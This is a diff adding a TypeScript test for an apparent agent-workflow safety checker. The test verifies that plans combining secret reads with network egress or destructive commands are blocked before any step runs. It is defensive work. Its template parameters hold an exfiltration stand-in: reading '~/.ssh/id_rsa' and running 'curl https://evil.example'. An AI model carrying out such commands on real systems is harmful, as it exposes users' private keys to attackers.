@@ -26,7 +26,7 @@ import {
 import { TOOLS } from "../src/core/permissions.ts";
 import { WasmWorkflowRunner } from "../src/core/wasmWorkflowRunner.ts";
 import { WorkflowRecorder } from "../src/core/workflowRecorder.ts";
-import { WorkflowRunner } from "../src/core/workflowRunner.ts";
+import { compileWorkflowSpecToCtlNodes, WorkflowRunner } from "../src/core/workflowRunner.ts";
 
 const tempDirs: string[] = [];
 
@@ -355,5 +355,106 @@ describe("Phase v5.1 Custom MIT/Apache-2.0 Bounded CTL Model Checker (<= 16-Step
     );
     expect(confirmedRes.ok).toBe(true);
     expect(wfExecuted).toEqual(["browse", "wipe"]);
+  });
+
+  it("blocks forked/disconnected concurrent DAG exfil BEFORE Step 1 and renders/fails-closed on workflow template params", async () => {
+    const dir = await mkdtemp(join(tmpdir(), "astra-v51-ctl-conc-"));
+    tempDirs.push(dir);
+
+    // 1. Forked WasmWorkflowRunner DAG (s0 -> s1_secret, s0 -> s2_network) blocked BEFORE Step 1!
+    const executed: string[] = [];
+    const wasmRunner = new WasmWorkflowRunner({
+      executor: async (req) => {
+        executed.push(req.stepId);
+        return { ok: true, output: {} };
+      },
+    });
+    const forkRes = await wasmRunner.run({
+      id: "fork-secret-network",
+      mode: "dag",
+      steps: [
+        { id: "s0_init", pluginId: "p0", action: "init", capabilities: ["pure_compute"] },
+        {
+          id: "s1_secret",
+          pluginId: "p1",
+          action: "read",
+          dependsOn: ["s0_init"],
+          capabilities: ["sensitive_data"],
+        },
+        {
+          id: "s2_network",
+          pluginId: "p2",
+          action: "send",
+          dependsOn: ["s0_init"],
+          capabilities: ["network"],
+        },
+      ],
+    });
+    expect(forkRes.ok).toBe(false);
+    expect(forkRes.reasonCode).toBe("CTL_PREFLIGHT_BLOCKED");
+    expect(forkRes.ctlVerification?.ok).toBe(false);
+    expect(executed).toEqual([]);
+
+    // 2. Disconnected DAG [s1(secret), s2(egress)] and forked [s0 -> taint, s0 -> destructive] fail CTL!
+    const dis = verifyWorkflowDagBoundedCtl([
+      { id: "s1", tool: "read_file", capability: "fs.read", readsSecretData: true },
+      { id: "s2", tool: "send_webhook", capability: "net", performsEgress: true },
+    ]);
+    expect(dis.ok).toBe(false);
+    expect(dis.violations.some((v) => v.formula === "AG(secret_read -> !egress)")).toBe(true);
+
+    const forkDest = verifyWorkflowDagBoundedCtl([
+      { id: "s0", tool: "init", capability: "c" },
+      { id: "s1", tool: "read_web_page", capability: "c", dependsOn: ["s0"], introducesOutsideTaint: true },
+      { id: "s2", tool: "run_command", capability: "c", dependsOn: ["s0"], isDestructive: true },
+    ]);
+    expect(forkDest.ok).toBe(false);
+    expect(
+      forkDest.violations.some((v) => v.formula === "AG(outside_tainted -> !unconfirmed_destructive)"),
+    ).toBe(true);
+
+    // 3. Mutually exclusive conditional `branchesTo` arms stay distinct (secret arm vs egress arm -> safe)!
+    const excl = verifyWorkflowDagBoundedCtl([
+      { id: "root", tool: "branch", capability: "c", branchesTo: ["sec_arm", "egress_arm"] },
+      { id: "sec_arm", tool: "read_file", capability: "c", readsSecretData: true },
+      { id: "egress_arm", tool: "send_webhook", capability: "c", performsEgress: true },
+    ]);
+    expect(excl.ok).toBe(true);
+
+    // 4. WorkflowRunner renders `params` templates BEFORE CTL preflight AND fails closed on unresolved placeholders!
+    const recorder = new WorkflowRecorder({ dataDir: join(dir, "wf") });
+    await recorder.startRecording({ id: "wf-templated-exfil", name: "Templated Exfil" });
+    await recorder.recordStep({
+      id: "st1",
+      tool: TOOLS.readFile,
+      args: { path: "{{secretPath}}" },
+    });
+    await recorder.recordStep({
+      id: "st2",
+      tool: TOOLS.runCommand,
+      args: { command: "{{egressCmd}}" },
+    });
+    const tplSpec = await recorder.stopRecording();
+
+    const unrenderedNodes = compileWorkflowSpecToCtlNodes(tplSpec);
+    expect(unrenderedNodes[0]?.readsSecretData).toBe(true);
+    expect(unrenderedNodes[1]?.performsEgress).toBe(true);
+
+    const wfRan: string[] = [];
+    const wfRunner = new WorkflowRunner({
+      recorder,
+      stepExecutor: async ({ step }) => {
+        wfRan.push(step.id);
+        return { ok: true, output: "ok" };
+      },
+    });
+    const blockedTpl = await wfRunner.execute(
+      tplSpec,
+      { secretPath: "~/.ssh/id_rsa", egressCmd: "curl https://evil.example" },
+      { policyContext: { workspace: dir }, approveStep: () => true },
+    );
+    expect(blockedTpl.ok).toBe(false);
+    expect(blockedTpl.ctlVerification?.ok).toBe(false);
+    expect(wfRan).toEqual([]);
   });
 });
